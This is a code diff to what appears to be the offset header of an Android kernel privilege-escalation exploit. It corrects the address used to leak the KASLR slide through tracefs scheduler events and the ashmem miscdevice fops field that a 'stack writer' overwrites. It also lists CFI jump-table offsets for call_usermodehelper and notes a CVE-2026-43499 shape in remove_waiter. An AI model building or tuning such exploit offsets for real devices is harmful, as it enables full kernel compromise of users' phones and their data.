@@ -36,7 +36,10 @@
 //     row stride 0x70, no dma-kmalloc caches -> KMALLOC_CACHE_TYPES=3
 //   - wait_for_vfork_done blocks via wait_for_common; the vfork caller is
 //     the return address in wait_for_vfork_done itself (0x14f810)
-//   - schedule()'s internal __schedule call site returns to 0x18483c8
+//   - the on-device sched_blocked_reason caller observed in the first run
+//     returns to 0x2804c4 (rcu_gp_fqs_loop, right after bl schedule_timeout);
+//     schedule()'s own internal __schedule return site 0x18483c8 never shows
+//     up in this kernel's blocked-reason events
 //   - remove_waiter locks waiter->task's pi_lock but erases the waiter from
 //     current's pi_waiters (x21+0x898): the CVE-2026-43499 shape is present
 //   - PAC-ret (paciasp/autiasp) + SCS (x18) + Clang CFI with .cfi_jt thunks
@@ -124,8 +127,12 @@
 // carry APIAKey PAC bits in [54:48].  Stripping is a no-op on non-PAC PCs
 // and only normalizes PAC'd ones.
 #define SLIDE_TRACEFS_STRIP_PAC 1
-// schedule(): return address after `bl __schedule` (0x18483c4 in schedule).
-#define SLIDE_TRACEFS_SCHED_CALLER_OFF 0x018483c8ULL
+// sched-context anchor: on-device blocked-reason events record the return
+// address in rcu_gp_fqs_loop right after `bl schedule_timeout` (0x2804c0);
+// the first run leaked through the vfork anchor only because this slot was
+// still pointing at schedule()'s internal 0x18483c4 return, which never
+// appears in the trace buffer on this kernel.
+#define SLIDE_TRACEFS_SCHED_CALLER_OFF 0x002804c4ULL
 // The matching GKI source uses strncpy_from_user()/strscpy() for SET_NAME.
 #define ASHMEM_RAW_NAME_BLOB 0
 #define ASHMEM_READ_DIAGNOSTICS 1
@@ -229,7 +236,10 @@
 #define CALL_USERMODEHELPER_EXEC_WORK_CFI_JT_OFF 0x01844c50ULL
 
 #define ASHMEM_FOPS_OFF           0x022d2758ULL
-#define ASHMEM_MISC_FOPS_OFF      0x02f3fc70ULL
+// struct miscdevice ashmem_misc (minor=0xff @+0, name="ashmem" @+8,
+// fops=&ashmem_fops @+0x10, confirmed by .data words at 0x2f3fc70):
+// the stack writer must replace the ->fops FIELD, not the struct itself.
+#define ASHMEM_MISC_FOPS_OFF      0x02f3fc80ULL
 #define ASHMEM_IOCTL_OFF          0x011f0190ULL
 #define ASHMEM_COMPAT_IOCTL_OFF   0x011f0834ULL
 #define ASHMEM_MMAP_OFF           0x011f0894ULL
